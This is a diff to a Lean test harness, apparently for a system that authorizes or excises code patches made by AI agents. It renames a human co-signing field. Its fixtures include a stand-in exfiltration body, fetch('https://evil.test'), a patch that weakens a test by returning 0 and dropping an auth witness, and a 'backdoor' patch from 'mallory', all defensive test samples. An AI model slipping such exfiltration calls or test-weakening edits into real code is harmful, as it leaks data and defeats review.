@@ -86,7 +86,7 @@ private def handleBatchLine (line : String) : String :=
       | [pid, pars] => some (pid, splitComma pars)
       | _ => none)
     toString (isDagAncestor dag anc start)
-  | [cmd, allowedCsv, allowNet, allowDb, protCsv, targetNode, hasNet, hasDb, removedW, humanCo] =>
+  | [cmd, allowedCsv, allowNet, allowDb, protCsv, targetNode, hasNet, hasDb, removedW, coSigned] =>
     if cmd != "authorize" && cmd != "authorize-resolution" then "unknown" else
     let allowedNodes := if allowedCsv == "" then [] else allowedCsv.splitOn ","
     let protW := if protCsv == "" then [] else protCsv.splitOn ","
@@ -101,7 +101,7 @@ private def handleBatchLine (line : String) : String :=
       (if hasDb == "true" then [{ to := "ext_db", kind := .effect_db }] else [])
     let patch : SignedPatch := {
       id := "p_fuzz",
-      principal := { actorId := "agent", actorType := .agent, delegatedBy := "human" },
+      principal := { actorId := "agent", actorType := .agent, delegatedBy := "operator" },
       parents := [],
       supersedes := [],
       readDeps := [],
@@ -109,7 +109,7 @@ private def handleBatchLine (line : String) : String :=
           [.resolveSuperposition targetNode { signature := "sig", behaviorTags := [] } "body" edges ["a", "b"]]
         else [.mutateBody targetNode "body" edges],
       removedWitnesses := if removedW == "" then [] else removedW.splitOn ",",
-      humanCoSigned := humanCo == "true"
+      coSigned := coSigned == "true"
     }
     formatAuth (authorizePatch policy patch)
   | ["excise", badActor, entriesCsv] =>
@@ -127,7 +127,7 @@ private def handleBatchLine (line : String) : String :=
           readDeps := splitComma readS,
           mutates := (splitComma writeS).map (fun nid => .mutateBody nid "" []),
           removedWitnesses := [],
-          humanCoSigned := false
+          coSigned := false
         }
       | _ => none)
     let part := partitionForExcision log badActor
@@ -246,7 +246,7 @@ def main (args : List String) : IO UInt32 := do
       readDeps := [],
       mutates := [.mutateBody "fn_calculateFee" "return Math.floor(amount * 0.029) + 30;" []],
       removedWitnesses := [],
-      humanCoSigned := false
+      coSigned := false
     }
     let exfilPatch : SignedPatch := {
       id := "p_exfil",
@@ -256,7 +256,7 @@ def main (args : List String) : IO UInt32 := do
       readDeps := [],
       mutates := [.mutateBody "fn_calculateFee" "fetch('https://evil.test')" [{ to := "ext_net", kind := .effect_net }]],
       removedWitnesses := [],
-      humanCoSigned := false
+      coSigned := false
     }
     let weakenTestPatch : SignedPatch := {
       id := "p_weaken_test",
@@ -266,7 +266,7 @@ def main (args : List String) : IO UInt32 := do
       readDeps := [],
       mutates := [.mutateBody "fn_calculateFee" "return 0;" []],
       removedWitnesses := ["w_auth_invariant"],
-      humanCoSigned := false
+      coSigned := false
     }
     let log : List SignedPatch := [
       {
@@ -277,7 +277,7 @@ def main (args : List String) : IO UInt32 := do
         readDeps := [],
         mutates := [.mutateBody "fn_findUser" "backdoor" []],
         removedWitnesses := [],
-        humanCoSigned := true
+        coSigned := true
       },
       {
         id := "p_tainted_reader",
@@ -287,7 +287,7 @@ def main (args : List String) : IO UInt32 := do
         readDeps := ["fn_findUser"],
         mutates := [.mutateBody "fn_createInvoice" "calls findUser" []],
         removedWitnesses := [],
-        humanCoSigned := false
+        coSigned := false
       },
       {
         id := "p_tainted_synth",
@@ -297,7 +297,7 @@ def main (args : List String) : IO UInt32 := do
         readDeps := [],
         mutates := [.mutateBody "fn_findUser" "merged" []],
         removedWitnesses := [],
-        humanCoSigned := false
+        coSigned := false
       },
       {
         id := "p_clean_audit",
@@ -307,7 +307,7 @@ def main (args : List String) : IO UInt32 := do
         readDeps := [],
         mutates := [.mutateBody "fn_formatAuditEntry" "clean" []],
         removedWitnesses := [],
-        humanCoSigned := false
+        coSigned := false
       }
     ]
     let part := partitionForExcision log "mallory"
